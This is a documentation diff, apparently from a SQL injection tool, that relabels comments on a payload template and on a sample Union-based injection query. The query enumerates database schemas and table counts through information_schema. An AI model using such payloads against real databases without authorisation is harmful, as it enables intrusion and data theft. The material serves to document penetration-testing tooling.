@@ -5,15 +5,15 @@ Any SQL part is defined by a unique `${tag}` and all tags are replaced by its co
 The entire template is roughly like the following:
 ```bash
 character insertion layer                                    # input prefix
-  ${indices}:Union or ${binary.mode} & ${test}:Time+Blind  # strategy layer
+  ${indices}:Union or ${binary.mode} & ${test}:Time+Blind    # strategy layer
     ${window}                                                # chars substring
       ${window.char}:Multibit+Bittest & ${bit}               # chars position index
         ${injection}:all                                     # main select
           ${database} ${table} ${fields}                     # all fields with main from
-            ${field.value}                                   # single field syntax
+            ${field.value}                                   # field syntax
               ${indice} & ${calibrator}                      # Union specific
-          ${limit}                                           # rows position
-            ${limit.value}                                   # rows position index
+          ${limit}                                           # rows index
+            ${limit.value}                                   # substring index
 ```
 #### Eg. Template applied to `Union` sample:
 ```sql
@@ -23,11 +23,11 @@ character insertion layer                                    # input prefix
       mid((                                                  # chars substring
         select group_concat(0x04,r,0x05,q,0x04 order by r separator 0x06)  # main select
         from(                                                # all fields with main from
-          select schema_name r,count(table_name)q            # single field syntax
+          select schema_name r,count(table_name)q            # field syntax
           from information_schema.tables 
           right join information_schema.schemata on schema_name=table_schema 
           group by r order by 1 
-          limit 0,65536                                      # rows position index
+          limit 0,65536                                      # rows index
         )x
       ),1,65537)
     ,''),0x01030307)
